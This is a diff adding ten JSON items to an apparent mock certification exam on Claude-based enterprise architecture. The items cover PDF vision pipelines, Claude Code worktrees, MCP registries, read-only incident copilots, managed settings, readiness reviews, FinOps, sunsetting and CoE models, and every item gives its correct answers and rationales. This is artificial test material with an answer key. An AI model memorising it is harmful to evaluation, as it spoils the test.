+      "setNumber": 7,
+      "difficulty": "advanced",
+      "domain": "Claude Models, Prompting, and Context Engineering",
+      "topics": [
+        "Multimodal",
+        "Vision PDFs",
+        "Document intelligence"
+      ],
+      "type": "multi",
+      "selectCount": 3,
+      "prompt": "A commercial property insurer parses complex scanned loss-run PDFs mixing handwritten adjuster margin notes, tight multi-column claim tables, and embedded roof-damage photographs. Which three multimodal engineering practices maximize accuracy and audit reliability? (Select three.)",
+      "options": [
+        "Compress every scanned PDF page down to tiny 200×200 pixel thumbnails to save input tokens regardless of whether fine table digits stay legible",
+        "Render pages at balanced resolution preserving crisp table digits and handwriting without wasting tokens on excessive 600-DPI raw bitmap scans",
+        "Pair visual page rendering with extracted OCR/structured table verification where exact financial digit precision drives downstream reserve math",
+        "Drop confidence metadata completely and force Claude to invent missing handwritten claim totals rather than flagging illegible smears for review",
+        "Discard embedded roof-damage photographs prior to inference whenever text paragraphs exist, ignoring visual hail or wind-damage indicators",
+        "Instruct Claude to emit page-level citations and explicit uncertainty flags routing illegible fields and blurred photos to human adjuster queues"
+      ],
+      "correctIndices": [
+        1,
+        2,
+        5
+      ],
+      "concept": "Production multimodal document pipelines balance image resolution against token budgets, cross-check numeric tables with OCR/structured extractors, and emit page-anchored uncertainty flags for HITL review.",
+      "missingCheck": "Test vision extraction explicitly on dense small-font digits and smudged handwriting—low-res thumbnails silently misread 3/8 or 5/6 decimal figures.",
+      "optionRationales": [
+        "Incorrect: Extreme 200×200 compression blurs small financial digits and handwritten notes, causing dangerous reserve miscalculations.",
+        "Correct: Balanced resolution preserves fine legibility for tables and handwriting while avoiding wasteful token bloat from oversized bitmaps.",
+        "Correct: Cross-verifying Claude's visual understanding against OCR/table extraction catches subtle numeric transcription errors on financial totals.",
+        "Incorrect: Forcing guesses on illegible handwriting injects silent fabricated numbers directly into regulated insurance loss runs.",
+        "Incorrect: Damage photographs contain essential claim context (severity, defect location) invisible inside brief text summaries.",
+        "Correct: Page-level citations plus explicit confidence flags direct human adjusters straight to blurry or ambiguous entries needing verification."
+      ],
+      "keyPoints": [
+        "Balanced DPI rendering",
+        "OCR cross-check",
+        "Page citations & flags"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-61",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "beginner",
+      "domain": "Developer Productivity and Operational Enablement",
+      "topics": [
+        "Claude Code",
+        "Plan mode",
+        "Git worktrees"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A senior engineering squad using Claude Code for multi-file refactors reports two recurring friction points: agents occasionally rewrite the wrong module before confirming intent, and parallel coding sessions collide over uncommitted edits in the same local working directory. Which workflow change fixes both immediately?",
+      "options": [
+        "Turn off Git version control locally during AI sessions and save backup copies of edited source folders onto shared desktop zip archives nightly",
+        "Run Claude Code directly against the protected `main` production branch with auto-push enabled so unfinished changes sync immediately across teammates",
+        "Require running only one single terminal command per engineer per day while forbidding developers from touching more than ten lines of code at once",
+        "Use plan-first review before executing multi-file edits and isolate concurrent Claude Code tasks inside separate Git worktrees on feature branches"
+      ],
+      "correctIndices": [
+        3
+      ],
+      "concept": "Plan-first verification catches wrong architectural directions before files change, while Git worktrees give parallel Claude Code agents isolated directories and branches with zero edit collisions.",
+      "missingCheck": "Separate planning from editing on cross-module refactors, and never run two autonomous coding agents inside the same shared working tree.",
+      "optionRationales": [
+        "Incorrect: Disabling Git destroys diffs, rollbacks, and peer code reviews—making AI-assisted refactoring far riskier and slower.",
+        "Incorrect: Auto-pushing unreviewed edits onto `main` breaks CI, introduces regressions, and bypasses engineering change controls.",
+        "Incorrect: Artificial daily line limits cripple productivity without solving wrong-module edits or directory collisions.",
+        "Correct: Plan mode aligns scope before modifying files, and Git worktrees keep concurrent feature sessions completely isolated and mergeable."
+      ],
+      "keyPoints": [
+        "Plan mode",
+        "Git worktrees",
+        "Branch isolation"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-62",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Developer Productivity and Operational Enablement",
+      "topics": [
+        "MCP registry",
+        "Golden templates",
+        "Platform enablement"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "In a 150-engineer organization, eight different squads have built duplicate internal MCP servers wrapping Jira, GitHub, and Postgres. Each implements incompatible auth logic, inconsistent error envelopes, and missing audit logging. Which platform-enablement investment eliminates duplication while raising baseline security?",
+      "options": [
+        "Publish a curated internal MCP registry backed by golden starter templates bundling standard SSO middleware, schema validation, and audit telemetry",
+        "Ban MCP servers outright across all engineering squads and require manual ticket copy-pasting inside browser windows to eliminate code duplication",
+        "Merge all eight incompatible MCP codebases untouched into one giant repository and instruct every squad to keep patching its own separate fork",
+        "Ask each squad independently to hire an external security contractor twice a year to audit its ad-hoc Jira and Postgres wrapper implementations"
+      ],
+      "correctIndices": [
+        0
+      ],
+      "concept": "A curated internal MCP registry and golden starter templates create paved roads—letting teams ship integrations rapidly with baked-in SSO, validation, and observability.",
+      "missingCheck": "When multiple squads duplicate core internal connectors, invest in a shared vetted registry and paved-road templates rather than banning the pattern.",
+      "optionRationales": [
+        "Correct: Central registry discovery plus hardened starter templates remove duplicated boilerplate and enforce consistent SSO, errors, and audit logs.",
+        "Incorrect: Banning MCP sacrifices major developer-productivity gains and encourages shadow workarounds instead of governed reuse.",
+        "Incorrect: Co-locating eight incompatible forks in one repo preserves every auth flaw and inconsistency without consolidating standards.",
+        "Incorrect: Repeating external audits across eight duplicate wrappers wastes budget without addressing root-cause fragmentation."
+      ],
+      "keyPoints": [
+        "Internal MCP registry",
+        "Golden templates",
+        "Paved-road security"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-63",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Developer Productivity and Operational Enablement",
+      "topics": [
+        "SRE enablement",
+        "Runbook triage",
+        "Read-only tools"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "An SRE leadership team wants a Claude incident-copilot inside Slack and PagerDuty to accelerate Sev-1 root-cause triage at 3:00 AM. Security worries a hallucinated suggestion could trigger destructive Kubernetes pod deletions or database failovers during an active outage. Which operational-enablement boundary delivers value safely?",
+      "options": [
+        "Grant the Slack copilot cluster-admin `kubectl delete` and primary database failover permissions so it remediates midnight pages autonomously with no alert",
+        "Equip the copilot strictly with read-only telemetry/log MCP tools grounded in versioned runbooks, requiring human SRE approval to execute remediations",
+        "Disconnect the copilot from all monitoring logs and runbooks so it offers generic textbook networking advice based purely on Slack channel titles",
+        "Paste full live production database credentials into Slack incident threads whenever a PagerDuty alert fires so engineers debug together rapidly"
+      ],
+      "correctIndices": [
+        1
+      ],
+      "concept": "Read-only triage copilots grounded in versioned runbooks dramatically cut MTTR during outages while eliminating autonomous destructive blast radius by keeping write execution strictly human-gated.",
+      "missingCheck": "Always separate read-only diagnostic assistance from destructive production mutation authority during high-stress Sev-1 incident workflows.",
+      "optionRationales": [
+        "Incorrect: Unsupervised cluster-admin mutations during ambiguous outages risk compounding a localized incident into a total platform outage.",
+        "Correct: Read-only observability tools plus runbook grounding speed hypothesis generation safely while keeping irreversible actions under human SRE control.",
+        "Incorrect: Stripping telemetry and runbooks leaves the copilot guessing blindly, wasting precious minutes during time-critical Sev-1 triage.",
+        "Incorrect: Exposing production database credentials inside chat channels violates basic security hygiene and creates permanent leakage risk."
+      ],
+      "keyPoints": [
+        "Read-only diagnostics",
+        "Runbook grounding",
+        "Human-gated remediation"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-64",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "advanced",
+      "domain": "Developer Productivity and Operational Enablement",
+      "topics": [
+        "Inner-source",
+        "Prompt library",
+        "Eval harness"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "Twelve autonomous product squads building Claude features independently maintain divergent retry wrappers, brittle prompt conventions, and incompatible LLM-judge scripts. Fixing one API header or guardrail pattern requires updating 12 separate repos manually. Which enablement model scales reuse without creating a central bottleneck?",
+      "options": [
+        "Centralize every single business prompt into one overloaded platform team and freeze all product squad releases behind a three-month intake queue",
+        "Encourage each of the twelve squads to keep writing bespoke retry logic and custom judge wrappers forever to maximize total engineering independence",
+        "Establish an inner-source repository of versioned prompt templates, shared eval harnesses, and thin gateway SDKs governed via CODEOWNERS PR reviews",
+        "Email copied ZIP folders of Python helper snippets to engineering managers monthly with instructions to paste updated files manually into local repos"
+      ],
+      "correctIndices": [
+        2
+      ],
+      "concept": "Inner-source prompt, eval, and SDK libraries combine shared engineering standards (retries, harnesses, security hooks) with federated CODEOWNERS contribution so squads move fast without reinventing wheels.",
+      "missingCheck": "Distinguish reusable shared mechanics (SDKs, eval runners, prompt patterns) from product-specific business rules so platform teams empower rather than bottleneck squads.",
+      "optionRationales": [
+        "Incorrect: Turning one central team into a gatekeeper for every domain prompt creates severe delivery queues across 12 product squads.",
+        "Incorrect: Duplicating retries, parsers, and judges across 12 repos multiplies bug surface and makes platform-wide updates painfully slow.",
+        "Correct: Federated inner-source packages with CODEOWNERS review distribute maintenance fairly while keeping standards, evals, and SDKs consistent.",
+        "Incorrect: Emailing ZIP snippets causes un-tracked drift, lacks semantic versioning, and bypasses automated CI testing completely."
+      ],
+      "keyPoints": [
+        "Inner-source library",
+        "Shared eval harness",
+        "CODEOWNERS governance"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-65",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "advanced",
+      "domain": "Developer Productivity and Operational Enablement",
+      "topics": [
+        "Claude Code",
+        "Managed settings",
+        "Enterprise security"
+      ],
+      "type": "multi",
+      "selectCount": 2,
+      "prompt": "A regulated fintech is rolling out Claude Code to 250 software engineers working in payment-processing repositories containing PCI scripts and sensitive configuration files. Before approving broad adoption, InfoSec demands strict runtime guardrails and audited model traffic. Which two enterprise controls satisfy these requirements? (Select two.)",
+      "options": [
+        "Allow every developer to configure personal consumer accounts and unrestricted bash auto-approval flags across payment repositories for faster coding",
+        "Deploy enterprise managed settings enforcing command/tool permission allowlists, sandboxed execution, and deny rules blocking secret and `.env` paths",
+        "Store production merchant API keys directly inside checked-in `CLAUDE.md` files so Claude Code authenticates automatically during local integration tests",
+        "Disable endpoint audit logging and token-usage telemetry completely so security teams remain unaware of which repositories developers refactor with AI",
+        "Route Claude Code traffic through approved enterprise cloud endpoints (Bedrock, Vertex AI, Foundry, or enterprise ZDR) with centralized audit logging"
+      ],
+      "correctIndices": [
+        1,
+        4
+      ],
+      "concept": "Secure enterprise Claude Code rollouts combine centrally pushed managed settings (allowlists, sandboxing, secret-path denies) with approved cloud/ZDR routing and centralized audit telemetry.",
+      "missingCheck": "Do not treat developer-local dotfiles as sufficient security enforcement—regulated environments require centrally managed policy settings and approved inference endpoints.",
+      "optionRationales": [
+        "Incorrect: Personal consumer accounts and unrestricted auto-approval bypass PCI governance, auditability, and enterprise data-protection contracts.",
+        "Correct: Managed settings enforce non-overridable tool allowlists, execution sandboxing, and deny patterns preventing unintended reads or leaks of secrets.",
+        "Incorrect: Committing live merchant keys into `CLAUDE.md` exposes credentials across Git history and violates foundational PCI-DSS rules.",
+        "Incorrect: Disabling audit logs prevents incident investigation, license tracking, and regulatory verification across payment codebases.",
+        "Correct: Routing traffic via Bedrock, Vertex AI, Foundry, or enterprise ZDR endpoints preserves data boundaries, cloud commit spend, and centralized logs."
+      ],
+      "keyPoints": [
+        "Managed settings",
+        "Secret-path deny rules",
+        "Approved cloud routing"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-66",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "beginner",
+      "domain": "Stakeholder Communication and Lifecycle Management",
+      "topics": [
+        "PoC to production",
+        "Readiness gate",
+        "Go-live criteria"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "After a successful 2-week executive demo with 12 hand-picked queries, a retail VP pressures the architect to launch the Claude shopping advisor directly to 50,000 live shoppers next Monday. The system has no load test, no golden eval suite, no rollback switch, and no guardrail review. What should the architect propose?",
+      "options": [
+        "Launch directly to all 50,000 shoppers on Monday morning and rely on customer complaints inside app-store reviews to discover major edge-case failures",
+        "Present a concise Production Readiness Review gate covering golden-set accuracy, load/SLA verification, security sign-off, observability, and canary rollback",
+        "Refuse the launch indefinitely with no concrete timeline, alternative rollout plan, or measurable criteria explaining what readiness looks like",
+        "Keep the demo running unmodified for 50,000 shoppers using a single developer's personal laptop API key while hiding projected token invoices"
+      ],
+      "correctIndices": [
+        1
+      ],
+      "concept": "Moving from an executive demo to customer-facing production requires an explicit, time-bound Production Readiness Review (PRR) tying go-live approval to measurable quality, load, security, and rollback gates.",
+      "missingCheck": "Translate engineering caution into a concrete, milestone-driven PRR checklist rather than either rushing blindly or giving an open-ended 'no.'",
+      "optionRationales": [
+        "Incorrect: Shipping an untested demo to 50,000 shoppers invites outages, hallucinations, throttling storms, and severe brand damage.",
+        "Correct: A focused PRR with clear exit criteria and canary rollout aligns leadership speed goals with accountable reliability, security, and cost controls.",
+        "Incorrect: Open-ended blocking without transparent criteria frustrates executives and fails to move the program responsibly toward launch.",
+        "Incorrect: Running production customer load through a personal API key breaks enterprise quota, billing, security, and SLA governance."
+      ],
+      "keyPoints": [
+        "Production Readiness Review",
+        "Canary rollout",
+        "Measurable exit gates"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-67",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Stakeholder Communication and Lifecycle Management",
+      "topics": [
+        "FinOps",
+        "Chargeback",
+        "Cost attribution"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A central AI platform team receives a single $180,000 monthly cloud invoice covering nine business units' Claude applications. With no usage attribution, business VPs accuse one another of driving budget overruns and resist funding platform reliability work. Which FinOps practice resolves friction and drives efficient behavior?",
+      "options": [
+        "Split the $180,000 monthly invoice evenly into $20,000 shares per unit regardless of actual token volume, cache efficiency, or model tier choices",
+        "Stop generating monthly cost breakdowns for executives and absorb all future unbudgeted LLM growth silently inside IT infrastructure overhead",
+        "Implement tag-based token, cache, and model-tier attribution with monthly showback dashboards, budget alerts, and right-sizing recommendations per unit",
+        "Throttle all nine business units equally whenever total company spend crosses $150,000—shutting down revenue-generating apps alongside internal tests"
+      ],
+      "correctIndices": [
+        2
+      ],
+      "concept": "Tag-based FinOps showback/chargeback attributes token, cache, and model-tier spend directly to owning business units, creating fair accountability and motivating optimization.",
+      "missingCheck": "Instrument tenant/cost-center tags on every LLM gateway request from day one—retroactive invoice splitting breeds conflict and kills optimization incentives.",
+      "optionRationales": [
+        "Incorrect: Equal flat splitting penalizes lean, cache-optimized teams while subsidizing wasteful un-tiered deployments elsewhere.",
+        "Incorrect: Hiding costs prevents executive capacity planning and masks runaway prompt loops or inefficient model choices.",
+        "Correct: Transparent attribution, alerts, and tiering advice empower each VP to balance AI business value directly against actual consumption.",
+        "Incorrect: Blanket company-wide throttling damages high-value customer apps to curb an unrelated internal experiment's spike."
+      ],
+      "keyPoints": [
+        "FinOps showback",
+        "Tag-based attribution",
+        "Right-sizing incentives"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-68",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Stakeholder Communication and Lifecycle Management",
+      "topics": [
+        "Expectation management",
+        "Probabilistic AI",
+        "Residual risk"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A General Counsel reviewing a new Claude contract-risk screener insists on a contractual guarantee of \"100% zero missed clauses forever,\" comparing it to deterministic ERP accounting formulas. How should the architect communicate realistically while building legal confidence?",
+      "options": [
+        "Agree verbally to the 100% zero-miss guarantee to win final budget sign-off quickly, assuming future prompt updates will eventually remove all edge cases",
+        "Cancel the contract-screener initiative immediately because probabilistic language models can never provide perfect mathematical certainty on prose",
+        "Explain only internal transformer matrix math and attention equations until the legal executive stops asking questions about residual contractual error rates",
+        "Reframe around calibrated precision/recall benchmarks, residual-risk framing, citation-backed verification, and layered HITL review SLAs for high-stakes terms"
+      ],
+      "correctIndices": [
+        3
+      ],
+      "concept": "Effective executive communication frames probabilistic AI honestly around measured precision/recall, known error profiles, citation traceability, and human-in-the-loop residual-risk controls.",
+      "missingCheck": "Never promise deterministic 100% perfection from an LLM—quantify current error rates transparently and pair automation with human verification SLAs.",
+      "optionRationales": [
+        "Incorrect: Promising impossible zero-error perfection creates severe credibility loss, legal exposure, and inevitable surprise when edge cases arise.",
+        "Incorrect: Canceling blindly overlooks massive triage value when human counsel reviews high-risk clauses assisted by cited screening.",
+        "Incorrect: Deep transformer math obscures business risk and alienates non-technical legal stakeholders seeking governance clarity.",
+        "Correct: Quantified precision/recall tradeoffs, verifiable citations, and explicit HITL review gates align legal risk tolerance honestly with AI capabilities."
+      ],
+      "keyPoints": [
+        "Probabilistic framing",
+        "Precision/recall tradeoffs",
+        "HITL residual risk"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-69",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "advanced",
+      "domain": "Stakeholder Communication and Lifecycle Management",
+      "topics": [
+        "Decommissioning",
+        "Lifecycle management",
+        "Sunset plan"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "An internal travel-policy Claude assistant launched 18 months ago has dropped to 3% monthly active employee usage after an ERP revamp added built-in policy hints. Meanwhile, it still consumes $4,500/month in vector database hosting, compliance recertifications, and SRE on-call burden. Which lifecycle decision reflects mature enterprise architecture?",
+      "options": [
+        "Execute a structured sunset: announce timeline to remaining users, transition them to the ERP tool, archive/delete stored data per policy, and record lessons",
+        "Leave the assistant running silently forever with zero security patching or model updates so the platform portfolio count looks larger on board slides",
+        "Delete all cloud infrastructure abruptly Friday evening with zero advance notification so remaining 3% power users immediately discover the ERP alternative",
+        "Double marketing spend on the redundant assistant and upgrade it to `claude-fable-5-2` hoping novel phrasing draws users back from built-in ERP hints"
+      ],
+      "correctIndices": [
+        0
+      ],
+      "concept": "Lifecycle ownership includes disciplined sunsetting—reclaiming stranded hosting, compliance, and on-call costs cleanly once adoption falls and native alternatives supersede a workload.",
+      "missingCheck": "Track active adoption and cost-per-active-user regularly so obsolete AI apps get formally retired rather than lingering as unpatched compliance liabilities.",
+      "optionRationales": [
+        "Correct: A planned sunset protects remaining users, enforces retention-policy deletion, frees recurring spend/compliance effort, and preserves institutional lessons.",
+        "Incorrect: Abandoning unpatched zombie apps creates needless security risk, recurring spend, and audit debt.",
+        "Incorrect: Abrupt unannounced deletion disrupts travelers mid-trip and damages internal trust in the AI platform team.",
+        "Incorrect: Spending premium model fees to fight a redundant native ERP feature wastes budget rather than optimizing the overall portfolio."
+      ],
+      "keyPoints": [
+        "Structured sunset",
+        "Data retention cleanup",
+        "Portfolio hygiene"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-70",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "advanced",
+      "domain": "Stakeholder Communication and Lifecycle Management",
+      "topics": [
+        "CoE operating model",
+        "RACI",
+        "Hub-and-spoke"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A global manufacturer scales from 1 pilot Claude assistant to 18 production workflows across Logistics, Quality, Legal, HR, and Finance. The original five-person central AI team is overwhelmed approving every minor prompt tweak and owning domain KPIs it does not understand. Which organizational operating model scales governance and velocity sustainably?",
+      "options": [
+        "Dissolve the central team completely and let each business unit buy unrelated cloud vendors, guardrails, and unmonitored API contracts independently",
+        "Transition to a federated hub-and-spoke CoE: central hub owns gateway, guardrails, and eval standards; domain spokes own prompts, workflows, and business KPIs",
+        "Triple the central approval committee headcount while prohibiting all five business units from editing domain prompts without executive-board sign-off",
+        "Assign sole ownership of all 18 production workflows, compliance attestations, and business-outcome KPIs to the IT helpdesk ticket-triage desk"
+      ],
+      "correctIndices": [
+        1
+      ],
+      "concept": "A federated hub-and-spoke Center of Excellence balances centralized platform/safety guardrails with decentralized domain ownership of prompts, workflows, and business KPIs.",
+      "missingCheck": "Define a crisp RACI split early as portfolios pass ~5–10 apps—fully centralized ownership bottlenecks delivery, while uncoordinated silos spawn shadow AI.",
+      "optionRationales": [
+        "Incorrect: Removing central guardrails spawns fragmented vendor contracts, duplicated gateways, and inconsistent security/compliance posture.",
+        "Correct: Hub-and-spoke CoE scales both speed and safety by pairing reusable central platforms/standards with accountable domain-squad ownership.",
+        "Incorrect: Larger approval committees slow iteration without solving the central team's lack of domain context across Logistics, Legal, and Finance.",
+        "Incorrect: IT helpdesks lack the architecture, legal, and domain authority required to govern 18 enterprise AI workflows."
+      ],
+      "keyPoints": [
+        "Hub-and-spoke CoE",
+        "Federated RACI",
+        "Scalable governance"
+      ]
+    }
+  ]
+}
